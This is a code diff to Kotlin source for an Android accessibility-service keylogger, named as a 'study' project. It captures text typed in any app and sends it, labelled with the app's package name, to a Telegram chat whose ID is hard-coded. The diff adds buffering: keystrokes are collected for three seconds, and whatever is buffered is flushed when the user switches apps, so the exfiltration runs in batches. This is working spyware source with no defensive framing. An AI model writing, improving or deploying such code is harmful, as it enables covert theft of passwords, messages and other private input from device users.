@@ -1,6 +1,8 @@
 package com.example.keyloggerstudy
 
 import android.accessibilityservice.AccessibilityService
+import android.os.Handler
+import android.os.Looper
 import android.util.Log
 import android.view.accessibility.AccessibilityEvent
 import android.view.accessibility.AccessibilityNodeInfo
@@ -18,6 +20,11 @@ class KeyloggerAccessibilityService : AccessibilityService() {
         private const val CHAT_ID = "8341942326"
     }
 
+    private val handler = Handler(Looper.getMainLooper())
+    private var lastPackageName: String = ""
+    private val textBuffer = StringBuilder()
+    private var flushRunnable: Runnable? = null
+
     override fun onAccessibilityEvent(event: AccessibilityEvent) {
         val eventType = event.eventType
         val packageName = event.packageName?.toString() ?: "unknown"
@@ -29,13 +36,16 @@ class KeyloggerAccessibilityService : AccessibilityService() {
                 val typedText = textList.joinToString(separator = "")
                 if (typedText.isNotBlank()) {
                     Log.d(TAG, "[TEXT CHANGED] App: $packageName | Teks: $typedText")
-                    sendTelegramMessage("🔑 [Keylogger] App: $packageName\nText: $typedText")
+                    bufferText(packageName, typedText)
                 }
             }
             AccessibilityEvent.TYPE_VIEW_FOCUSED -> {
                 Log.d(TAG, "[VIEW FOCUSED] App: $packageName | Node: $className")
             }
             AccessibilityEvent.TYPE_WINDOW_STATE_CHANGED -> {
+                if (packageName != lastPackageName) {
+                    flushAndSend()
+                }
                 Log.d(TAG, "[WINDOW STATE] App: $packageName | Window: $className")
             }
         }
@@ -43,6 +53,39 @@ class KeyloggerAccessibilityService : AccessibilityService() {
         val rootNode: AccessibilityNodeInfo? = rootInActiveWindow
         if (rootNode != null) {
             rootNode.recycle()
+        }
+    }
+
+    private fun bufferText(packageName: String, text: String) {
+        if (packageName != lastPackageName) {
+            flushAndSend()
+            lastPackageName = packageName
+            textBuffer.setLength(0)
+        }
+
+        textBuffer.setLength(0)
+        textBuffer.append(text)
+
+        if (flushRunnable != null) {
+            handler.removeCallbacks(flushRunnable!!)
+        }
+
+        flushRunnable = Runnable {
+            flushAndSend()
+        }
+        // Debounce 3 detik agar pengetikan digabung (batching) sebelum dikirim ke Telegram
+        handler.postDelayed(flushRunnable!!, 3000)
+    }
+
+    private fun flushAndSend() {
+        if (textBuffer.isNotEmpty() && lastPackageName.isNotBlank()) {
+            val pkg = lastPackageName
+            val txt = textBuffer.toString()
+            if (txt.isNotBlank()) {
+                Log.d(TAG, "[TEXT BUFFERED SENT] App: $pkg | Teks: $txt")
+                sendTelegramMessage("🔑 [Keylogger] App: $pkg\nText: $txt")
+            }
+            textBuffer.clear()
         }
     }
 
